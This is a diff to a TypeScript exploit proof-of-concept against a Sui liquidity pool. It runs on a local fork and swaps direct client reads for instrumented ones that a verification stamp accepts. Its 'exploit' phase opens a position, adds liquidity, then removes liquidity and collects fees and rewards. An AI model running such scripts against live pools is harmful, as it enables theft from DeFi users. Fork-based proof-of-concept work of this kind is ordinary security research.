@@ -14,7 +14,7 @@
 //           (First candidate 0x520e... refused: >1000 objects, dealCoin cap.)
 //  tick encoding: live OpenPositionEvents show bits=tick for positive ticks
 //           (e.g. 74580..74640 on this pool); range below straddles pin tick.
-import { createFork, selectCoinObjects } from 'suiforge';
+import { createFork, fetchObjects, selectCoinObjects } from 'suiforge';
 import { computeStamp, formatStamp } from 'suiforge/stamp';
 import { Transaction } from '@mysten/sui/transactions';
 
@@ -80,7 +80,7 @@ const before = await balances('before open');
 
 fork.phase('exploit');
 // --- Tx1: open position + add liquidity, exact pay via receipt amounts ---
-const usdcCoins = await selectCoinObjects(fork.client, lp.address, USDC);
+const usdcCoins = await selectCoinObjects(fork, lp.address, USDC);  // instrumented read (fork.client is private)
 console.log('usdc coin objects', J(usdcCoins));
 if (!usdcCoins.length) throw new Error('no USDC coin object to split from');
 const tx1 = new Transaction();
@@ -123,15 +123,18 @@ const positionId = posChange?.objectId ?? openEvent?.fields?.position;
 console.log('position NFT id', positionId, 'changedObject', J(posChange ?? null));
 if (!positionId) throw new Error('position id not found in effects/events');
 
-// Verify NFT owned by lp on fork (owned-objects read, seed-bounded).
+// Verify NFT owned by lp on fork via instrumented fetchObjects
+// (fork.client is private; rawClient would cap the stamp YELLOW).
+// Owner of the exact position id is a stronger check than an
+// owned-objects enumeration, which is seed-bounded.
 try {
-  const owned = await fork.client.core.getOwnedObjects({
-    address: lp.address,
-    type: '0x1eabed72c53feb3805120a081dc15963c204dc8d091542592abaf7a35689b2fb::position::Position',
-  });
-  console.log('owned Position objects', J(owned).slice(0, 2000));
+  const posFetch = await fetchObjects(fork, [positionId]);
+  const posObj = posFetch.objects.get(positionId);
+  console.log('Position object', J(posObj ?? null).slice(0, 2000));
+  console.log('Position owner is lp:', posObj?.owner?.kind === 'address' &&
+    posObj.owner.address === lp.address);
 } catch (e) {
-  console.log('owned Position read failed', String(e).slice(0, 500));
+  console.log('Position read failed', String(e).slice(0, 500));
 }
 
 // --- Tx2: remove all liquidity + collect fees + collect rewards ---
